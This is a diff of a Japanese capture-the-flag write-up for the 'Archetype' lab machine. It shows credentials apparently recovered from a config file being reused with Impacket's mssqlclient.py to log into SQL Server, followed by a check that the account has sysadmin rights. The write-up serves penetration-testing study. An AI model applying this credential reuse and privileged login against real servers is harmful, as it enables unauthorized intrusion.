@@ -123,10 +123,58 @@ prod.dtsConfig を見てみると、ID/Passwordが記載されていた。
 
 #impacket [github](https://github.com/SecureAuthCorp/impacket/tree/impacket_0_9_24/examples) というpythonライブラリに、mssqlclient.pyというモノがある。
 
+```UserID=ARCHETYPE\sql_svc, Password=M3g4c0rp123```を元に、
+SQL Serverに接続する。
+このとき```-windows-auth```を付ける必要がある。
+
+[ここのページ](https://desktop.arcgis.com/ja/arcmap/10.3/manage-data/gdbs-in-sql-server/comparison-os-db-authentication-sqlserver.htm)によると、
+SQL Serverへの認証はWindows認証とデータベース認証の2種類が選択でき、
+WIndowsログインに使う認証を使うのが前者、SQL Server内でアカウントを作成して使用するのが後者らしい。
+
+今回、SMBで取得したデータはWindowsアカウントに関するモノだったのでWindows認証でアクセスする必要がある。
 
 ```text
-┌──(kali㉿kali)-[~/tool/impacket]
-└─$ psexec.py administrator:@10.129.59.146
+$ mssqlclient.py                                                             
+Impacket v0.9.25.dev1+20211027.123255.1dad8f7f - Copyright 2021 SecureAuth Corporation
+
+usage: mssqlclient.py [-h] [-port PORT] [-db DB] [-windows-auth] [-debug] [-file FILE] [-hashes LMHASH:NTHASH] [-no-pass] [-k] [-aesKey hex key] [-dc-ip ip address] target
+
+TDS client implementation (SSL supported).
+
+positional arguments:
+  target                [[domain/]username[:password]@]<targetName or address>
+
+optional arguments:
+  -h, --help            show this help message and exit
+  -port PORT            target MSSQL port (default 1433)
+  -db DB                MSSQL database instance (default None)
+  -windows-auth         whether or not to use Windows Authentication (default False)
+  -debug                Turn DEBUG output ON
+  -file FILE            input file with commands to execute in the SQL shell
+
+authentication:
+  -hashes LMHASH:NTHASH
+                        NTLM hashes, format is LMHASH:NTHASH
+  -no-pass              don't ask for password (useful for -k)
+  -k                    Use Kerberos authentication. Grabs credentials from ccache file (KRB5CCNAME) based on target parameters. If valid credentials cannot be found, it will use the ones specified in the command line
+  -aesKey hex key       AES key to use for Kerberos Authentication (128 or 256 bits)
+  -dc-ip ip address     IP Address of the domain controller. If ommited it use the domain part (FQDN) specified in the target parameter
+
+
+$ mssqlclient.py ARCHETYPE/sql_svc@10.129.46.122 -windows-auth
+
+```
+
+ログインできたアカウントの権限を確認すると、
+systemadminであることが分かった。
+
+```
+SQL> SELECT IS_SRVROLEMEMBER('sysadmin')
+
+
+-----------
+
+          1
 ```
 
 
